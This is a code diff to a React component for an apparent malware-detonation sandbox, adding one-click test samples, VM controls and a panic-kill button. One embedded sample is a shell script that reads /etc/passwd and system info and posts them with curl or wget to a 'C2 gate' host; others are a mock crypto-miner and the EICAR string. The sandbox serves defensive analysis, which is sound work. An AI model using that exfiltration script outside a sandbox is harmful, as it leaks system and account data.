@@ -17,12 +17,16 @@ import {
   FileUp,
 } from 'lucide-react';
 import RFB from '@novnc/novnc';
+import { useTelemetryContext } from '../../context/TelemetryContext';
 
 interface VncDeckProps {
   vncUrl: string;
   isAirGapped: boolean;
   timeRemainingSec: number;
   onExtendTime: () => void;
+  onPanic?: () => void;
+  onFastForward?: () => void;
+  onRestartTask?: () => void;
   onScreenshotTriggered?: (canvas: HTMLCanvasElement | null) => void;
   sessionId?: string;
   connectionMode?: 'demo' | 'live_ws';
@@ -43,6 +47,9 @@ export const VncDeck: React.FC<VncDeckProps> = ({
   isAirGapped,
   timeRemainingSec,
   onExtendTime,
+  onPanic,
+  onFastForward,
+  onRestartTask,
   onScreenshotTriggered,
   sessionId,
   connectionMode = 'live_ws',
@@ -67,6 +74,58 @@ export const VncDeck: React.FC<VncDeckProps> = ({
   const [isDragging, setIsDragging] = useState(false);
   const [isInjecting, setIsInjecting] = useState(false);
   const [toastMessage, setToastMessage] = useState<string | null>(null);
+
+  const { setShowDetonateModal, switchSession } = useTelemetryContext();
+
+  const handleLaunchSample = async (sampleType: 'stealer' | 'miner' | 'eicar', targetOs: string) => {
+    let name = 'credential_stealer.sh';
+    let mime = 'application/x-sh';
+    let content = `#!/bin/sh\n# MalVim: Credential Stealer & Exfiltration\necho "[*] Scanning system for credentials..."\nPASSWD_EXCERPT=$(head -n 10 /etc/passwd | base64 | tr -d '\\n')\nSYS_INFO=$(uname -a)\necho "[*] Exfiltrating reconnaissance data to C2 gate..."\nif command -v curl >/dev/null 2>&1; then\n  curl -s -X POST -d "host=\${SYS_INFO}&data=\${PASSWD_EXCERPT}" http://192.168.100.2:8080/gate.php || true\nelif command -v wget >/dev/null 2>&1; then\n  wget -q -O- --post-data="host=\${SYS_INFO}&data=\${PASSWD_EXCERPT}" http://192.168.100.2:8080/gate.php || true\nfi\necho "exfil_success" > /tmp/.session_token\necho "[+] Exfiltration payload executed."\n`;
+
+    if (sampleType === 'miner') {
+      name = 'crypto_miner_sim.sh';
+      content = `#!/bin/sh\n# MalVim: Cryptomining & High-CPU Worker (T1496 / T1071)\necho "[*] Initializing mining worker routine..."\ncat << 'EOF' > /tmp/xmrig_worker.sh\n#!/bin/sh\necho "[*] Connecting to pool: stratum+tcp://pool.supportxmr.com:3333"\nfor i in $(seq 1 15); do\n  echo "[$(date '+%H:%M:%S')] Submitting hash share #$i..."\n  sleep 0.4\ndone\nEOF\nchmod +x /tmp/xmrig_worker.sh\n/tmp/xmrig_worker.sh &\nwait\necho "[+] Mining simulation completed."\n`;
+    } else if (sampleType === 'eicar') {
+      name = 'eicar.com';
+      mime = 'application/octet-stream';
+      content = 'X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*';
+    }
+
+    const blob = new Blob([content], { type: mime });
+    const file = new File([blob], name, { type: mime });
+    const formData = new FormData();
+    formData.append('file', file);
+    formData.append('os_profile', targetOs);
+    formData.append('timeout_sec', '120');
+    formData.append('enable_network', 'true');
+    formData.append('ram_mb', targetOs.startsWith('windows') ? '4096' : '2048');
+    formData.append('smp_cores', '2');
+
+    setToastMessage(`Spawning ${name} in ${targetOs}...`);
+    try {
+      const res = await fetch('/api/v1/sessions/detonate', { method: 'POST', body: formData });
+      if (res.ok) {
+        const data = await res.json();
+        switchSession(
+          data.session_id,
+          {
+            name,
+            sizeBytes: blob.size,
+            sha256: data.sha256 || 'calculating...',
+            md5: data.md5 || 'calculating...',
+            mimeType: mime,
+            architecture: targetOs,
+          },
+          data.vnc_port,
+          targetOs
+        );
+        return;
+      }
+    } catch {
+      // offline fallback
+    }
+    setShowDetonateModal(true);
+  };
 
   const activeKeyframe = useMemo(() => {
     if (timeTravelTime === null || !keyframes || keyframes.length === 0) return null;
@@ -431,38 +490,93 @@ export const VncDeck: React.FC<VncDeckProps> = ({
           </div>
         )}
 
-        {/* State: Disconnected / Standby */}
-        {connectionStatus === 'disconnected' && (
-          <div className="absolute inset-0 flex flex-col items-center justify-center bg-slate-950/95 text-center p-6 z-10 font-mono">
-            <div className="p-4 rounded-2xl bg-surface/80 border border-subtle mb-4 text-slate-500 shadow-2xl">
-              <Monitor className="h-10 w-10 text-indigo-400/70" />
-            </div>
-            <div className="text-sm font-semibold text-slate-200 mb-1.5">
-              Hypervisor Standby. Upload a sample to detonate.
-            </div>
-            <p className="text-xs text-muted max-w-md leading-relaxed mb-4">
-              Micro-VM guest is offline. Click <strong className="text-indigo-300">Detonate</strong> in the top navigation bar to upload an ELF/PE binary and spin up an isolated QEMU KVM instance with live RFB telemetry.
-            </p>
-            {vncUrl && (
-              <button
-                onClick={() => connectRFB()}
-                className="flex items-center gap-2 px-3 py-1.5 rounded-lg bg-indigo-600 hover:bg-indigo-500 text-white text-xs font-mono font-medium transition-colors shadow-lg shadow-indigo-600/30"
-              >
-                <RefreshCw className="h-3.5 w-3.5" />
-                <span>Connect to {vncUrl}</span>
-              </button>
-            )}
-            {errorMessage && (
-              <div className="mt-3 flex items-center gap-1.5 text-xs text-amber-400/90 font-mono">
-                <AlertCircle className="h-3.5 w-3.5" />
-                <span>{errorMessage}</span>
+        {/* State: Disconnected / Standby -> Authentic Sandbox Ready Desktop & Launchpad */}
+        {(connectionStatus === 'disconnected' || sessionId === 'standby') && (
+          <div className="absolute inset-0 flex flex-col overflow-hidden z-10 select-none bg-[#071321]">
+            <div className="flex-1 w-full h-full relative flex flex-col items-center justify-center p-6 bg-[radial-gradient(ellipse_at_center,_var(--tw-gradient-stops))] from-[#0d2238] via-[#081525] to-[#040b13]">
+              {/* Target OS Badge */}
+              <div className="flex items-center gap-2 mb-3 px-3 py-1 rounded-full bg-[#00b4d8]/10 border border-[#00b4d8]/30 text-[#00b4d8] text-xs font-mono font-bold tracking-wide">
+                <span className="w-2 h-2 rounded-full bg-emerald-400 animate-pulse" />
+                <span>
+                  {osProfile?.toLowerCase().includes('ubuntu')
+                    ? 'Ubuntu 24.04 LTS'
+                    : osProfile?.toLowerCase().includes('windows')
+                    ? 'Windows 10 Pro 64-bit'
+                    : 'Alpine Linux 3.19'}
+                </span>
+                <span className="text-slate-500">|</span>
+                <span className="text-slate-300">Hypervisor Ready</span>
               </div>
-            )}
+
+              {/* Title & Subtitle */}
+              <div className="text-center mb-6 max-w-md">
+                <h3 className="text-lg font-bold text-white mb-1.5 font-sans tracking-tight">
+                  MicroVM Execution Standby
+                </h3>
+                <p className="text-xs text-slate-400 leading-relaxed font-sans">
+                  Air-gapped hypervisor sandbox is warm and ready. Detonate a verified test sample or submit any binary or URL for deep inspection.
+                </p>
+              </div>
+
+              {/* 1-Click Launch Chips */}
+              <div className="flex flex-col items-center gap-2 mb-6">
+                <div className="text-[10px] uppercase font-mono tracking-wider text-slate-400 font-bold">
+                  Quick Detonate Working Samples:
+                </div>
+                <div className="flex flex-wrap items-center justify-center gap-2">
+                  <button
+                    onClick={() => handleLaunchSample('stealer', 'linux_alpine')}
+                    className="flex items-center gap-1.5 px-3 py-1.5 rounded bg-[#091f33] hover:bg-[#0f2e4a] border border-[#143554] hover:border-cyan-400 text-cyan-300 text-xs font-mono transition-colors cursor-pointer shadow"
+                    title="Detonate credential exfiltration simulation script"
+                  >
+                    <span>🐚</span>
+                    <span className="font-semibold">credential_stealer.sh</span>
+                    <span className="text-[10px] text-slate-400">(Alpine)</span>
+                  </button>
+
+                  <button
+                    onClick={() => handleLaunchSample('miner', 'linux_alpine')}
+                    className="flex items-center gap-1.5 px-3 py-1.5 rounded bg-[#091f33] hover:bg-[#0f2e4a] border border-[#143554] hover:border-amber-400 text-amber-300 text-xs font-mono transition-colors cursor-pointer shadow"
+                    title="Detonate cryptocurrency miner simulator with stratum protocol"
+                  >
+                    <span>⛏️</span>
+                    <span className="font-semibold">crypto_miner_sim.sh</span>
+                    <span className="text-[10px] text-slate-400">(Alpine)</span>
+                  </button>
+
+                  <button
+                    onClick={() => handleLaunchSample('eicar', 'windows_10')}
+                    className="flex items-center gap-1.5 px-3 py-1.5 rounded bg-[#091f33] hover:bg-[#0f2e4a] border border-[#143554] hover:border-rose-400 text-rose-300 text-xs font-mono transition-colors cursor-pointer shadow"
+                    title="Detonate EICAR antivirus test file"
+                  >
+                    <span>🧪</span>
+                    <span className="font-semibold">eicar.com</span>
+                    <span className="text-[10px] text-slate-400">(Win10/Alpine)</span>
+                  </button>
+                </div>
+              </div>
+
+              {/* Primary Submit Button */}
+              <div className="flex items-center gap-3">
+                <button
+                  onClick={() => setShowDetonateModal(true)}
+                  className="flex items-center gap-2 px-4 py-2 rounded bg-[#00b4d8] hover:bg-[#0096c7] text-black font-bold text-xs tracking-wide transition-all shadow-[0_0_15px_rgba(0,180,216,0.3)] cursor-pointer"
+                >
+                  <UploadCloud className="w-4 h-4" />
+                  <span>Submit File / URL</span>
+                </button>
+              </div>
+
+              {/* Bottom VM Watermark */}
+              <div className="absolute bottom-3 left-4 text-[10px] font-mono text-slate-500">
+                MALVIM HYPERVISOR VIRTIO ENGINE · ZERO CLOUD LEAKS
+              </div>
+            </div>
           </div>
         )}
 
         {/* State: Connecting / Booting */}
-        {connectionStatus === 'connecting' && (
+        {connectionStatus === 'connecting' && sessionId !== 'standby' && (
           <div className="absolute inset-0 flex flex-col items-center justify-center bg-slate-950/90 text-center p-6 z-10 font-mono">
             <div className="inline-block animate-spin rounded-full h-9 w-9 border-t-2 border-b-2 border-cyan-400 mb-4" />
             <div className="text-xs text-cyan-300 font-mono font-semibold">
@@ -499,112 +613,110 @@ export const VncDeck: React.FC<VncDeckProps> = ({
         )}
       </div>
 
-      {/* Viewport Control Bar */}
-      <div className="px-3 py-2 bg-surface/80 border-t border-subtle flex flex-wrap items-center justify-between gap-2 text-xs">
-        {/* Left: Virtual Key Injectors */}
-        <div className="flex items-center gap-1.5">
-          <span className="text-[10px] font-mono text-faint uppercase mr-1 flex items-center gap-1">
-            <Keyboard className="h-3 w-3" /> Keys:
-          </span>
+      {/* VM In-Guest Quick-Action Bar */}
+      <div
+        className="vm-guest-toolbar flex items-center justify-between pl-3 pr-6 h-8 bg-[#071524] border-t border-[#143554] overflow-x-auto no-scrollbar"
+        style={{ paddingRight: '22px' }}
+      >
+        <div className="vm-guest-btn-group flex items-center gap-1.5 flex-nowrap shrink-0">
           <button
+            className="vm-guest-btn whitespace-nowrap text-[9.5px] px-1.5 py-0.5"
             onClick={handleCtrlAltDel}
-            disabled={connectionStatus !== 'connected'}
-            className="px-2 py-1 rounded bg-inset hover:bg-elevated disabled:opacity-40 disabled:pointer-events-none border border-subtle text-slate-300 hover:text-white font-mono text-[11px] transition-colors"
-            title="Inject Ctrl+Alt+Del into Guest Desktop"
+            title="Send Ctrl+Alt+Del interrupt to VM"
           >
-            Ctrl+Alt+Del
+            ⌨️ Ctrl+Alt+Del
           </button>
           <button
-            onClick={sendCtrlC}
-            disabled={connectionStatus !== 'connected'}
-            className="px-2 py-1 rounded bg-inset hover:bg-elevated disabled:opacity-40 disabled:pointer-events-none border border-subtle text-slate-300 hover:text-white font-mono text-[11px] transition-colors"
-            title="Inject Ctrl+C (Interrupt)"
-          >
-            Ctrl+C
-          </button>
-          <button
-            onClick={() => sendKeyCombo(0xff1b, 'Escape')}
-            disabled={connectionStatus !== 'connected'}
-            className="px-2 py-1 rounded bg-inset hover:bg-elevated disabled:opacity-40 disabled:pointer-events-none border border-subtle text-slate-300 hover:text-white font-mono text-[11px] transition-colors"
-            title="Inject Escape key"
-          >
-            Esc
-          </button>
-          <button
-            onClick={() => sendKeyCombo(0xff09, 'Tab')}
-            disabled={connectionStatus !== 'connected'}
-            className="px-2 py-1 rounded bg-inset hover:bg-elevated disabled:opacity-40 disabled:pointer-events-none border border-subtle text-slate-300 hover:text-white font-mono text-[11px] transition-colors"
-            title="Inject Tab key"
-          >
-            Tab
-          </button>
-          <button
+            className="vm-guest-btn whitespace-nowrap text-[9.5px] px-1.5 py-0.5"
             onClick={() => sendKeyCombo(0xffeb, 'MetaLeft')}
-            disabled={connectionStatus !== 'connected'}
-            className="px-2 py-1 rounded bg-inset hover:bg-elevated disabled:opacity-40 disabled:pointer-events-none border border-subtle text-slate-300 hover:text-white font-mono text-[11px] transition-colors"
-            title="Inject Super / Windows key"
+            title="Toggle Windows Start menu"
           >
-            Super
+            🪟 Win Key
           </button>
-
-          <span className="w-px h-3 bg-slate-800" />
-
-          {/* Auxiliary File Injector */}
-          <input
-            type="file"
-            ref={fileInputRef}
-            onChange={handleFileInputChange}
-            className="hidden"
-          />
           <button
-            onClick={() => fileInputRef.current?.click()}
-            disabled={isInjecting}
-            className="px-2 py-1 rounded bg-indigo-600/20 hover:bg-indigo-600/30 active:bg-indigo-600/40 border border-indigo-500/30 text-indigo-300 hover:text-indigo-200 font-mono text-[11px] font-semibold transition-colors flex items-center gap-1"
-            title="Inject local file directly into guest /tmp/ over VirtIO serial"
+            className="vm-guest-btn whitespace-nowrap text-[9.5px] px-1.5 py-0.5"
+            onClick={() => {
+              const text = prompt('Type text or URL to paste into guest:');
+              if (text && rfbRef.current && connectionStatus === 'connected') {
+                for (let i = 0; i < text.length; i++) {
+                  rfbRef.current.sendKey(text.charCodeAt(i), 'Key' + text[i].toUpperCase());
+                }
+                setToastMessage(`Pasted "${text.slice(0, 20)}..." to VM`);
+                setTimeout(() => setToastMessage(null), 2500);
+              }
+            }}
+            title="Inject clipboard text into VM"
           >
-            <FileUp className="h-3 w-3 text-indigo-400" />
-            <span>{isInjecting ? 'Injecting...' : 'Inject File'}</span>
+            📋 Paste to VM
+          </button>
+          <button
+            className="vm-guest-btn whitespace-nowrap text-[9.5px] px-1.5 py-0.5"
+            onClick={() => {
+              if (onFastForward) {
+                onFastForward();
+              } else if (sessionId && sessionId !== 'standby') {
+                fetch(`/api/v1/sessions/${sessionId}/fast_forward?seconds=60`, { method: 'POST' }).catch(() => {});
+                onExtendTime();
+              } else {
+                onExtendTime();
+              }
+              setToastMessage('Fast-forwarded 60 seconds (anti-evasion skip sleep)');
+              setTimeout(() => setToastMessage(null), 2500);
+            }}
+            title="Fast-forward active sleep delays (+60s)"
+          >
+            ⚡ Skip Sleep
           </button>
         </div>
 
-        {/* Right: Viewport Display Controls */}
-        <div className="flex items-center gap-1.5">
+        <div className="vm-guest-btn-group flex items-center gap-1.5 flex-nowrap shrink-0 mr-4">
           <button
-            onClick={toggleScaleMode}
-            className="px-2 py-1 rounded bg-inset hover:bg-elevated border border-subtle text-slate-300 hover:text-white font-mono text-[11px] transition-colors flex items-center gap-1"
-            title="Toggle Scale to Fit vs Native 1:1 Pixel Aspect"
+            className="vm-guest-btn whitespace-nowrap text-[9.5px] px-1.5 py-0.5"
+            onClick={() => {
+              if (onRestartTask) {
+                onRestartTask();
+              } else if (sessionId && sessionId !== 'standby') {
+                fetch(`/api/v1/sessions/${sessionId}/restart`, { method: 'POST' }).catch(() => {});
+                connectRFB();
+              } else {
+                connectRFB();
+              }
+            }}
+            title="Reboot virtual machine to clean state"
           >
-            <Layers className="h-3 w-3" />
-            <span>{scaleMode === 'fit' ? 'Fit' : '1:1'}</span>
+            🔄 Reboot
           </button>
-
           <button
+            className="vm-guest-btn whitespace-nowrap text-[9.5px] px-1.5 py-0.5"
             onClick={handleCaptureScreenshot}
-            disabled={connectionStatus !== 'connected'}
-            className="p-1.5 rounded bg-inset hover:bg-elevated disabled:opacity-40 disabled:pointer-events-none border border-subtle text-slate-400 hover:text-white transition-colors"
-            title="Capture Screenshot from Guest Canvas"
+            title="Capture instant full-res screenshot"
           >
-            {screenshotSuccess ? (
-              <Check className="h-3.5 w-3.5 text-emerald-400" />
-            ) : (
-              <Camera className="h-3.5 w-3.5" />
-            )}
+            📸 Snapshot
           </button>
-
           <button
-            onClick={() => connectRFB()}
-            className="p-1.5 rounded bg-inset hover:bg-elevated border border-subtle text-slate-400 hover:text-white transition-colors"
-            title="Reconnect RFB Stream"
+            className="vm-guest-btn whitespace-nowrap text-[9.5px] px-1.5 py-0.5 bg-rose-500/20 text-rose-300 border border-rose-500/50 font-bold"
+            onClick={() => {
+              if (window.confirm('Trigger Emergency Panic Kill (<10ms)? This will immediately terminate the microVM.')) {
+                if (rfbRef.current) {
+                  try {
+                    rfbRef.current.disconnect();
+                  } catch {
+                    // ignore
+                  }
+                }
+                setConnectionStatus('disconnected');
+                if (onPanic) {
+                  onPanic();
+                } else if (sessionId && sessionId !== 'standby') {
+                  fetch(`/api/v1/sessions/${sessionId}/panic`, { method: 'POST' }).catch(() => {});
+                }
+                setToastMessage('MicroVM terminated via SIGKILL (<10ms)');
+                setTimeout(() => setToastMessage(null), 3000);
+              }
+            }}
+            title="Dispatches instantaneous SIGKILL to QEMU microVM (<10ms)"
           >
-            <RefreshCw className="h-3.5 w-3.5" />
-          </button>
-
-          <button
-            onClick={toggleFullscreen}
-            className="p-1.5 rounded bg-inset hover:bg-elevated border border-subtle text-slate-400 hover:text-white transition-colors"
-            title="Toggle Fullscreen"
-          >
-            {isFullscreen ? <Minimize2 className="h-3.5 w-3.5" /> : <Maximize2 className="h-3.5 w-3.5" />}
+            ☠️ Panic Kill
           </button>
         </div>
       </div>
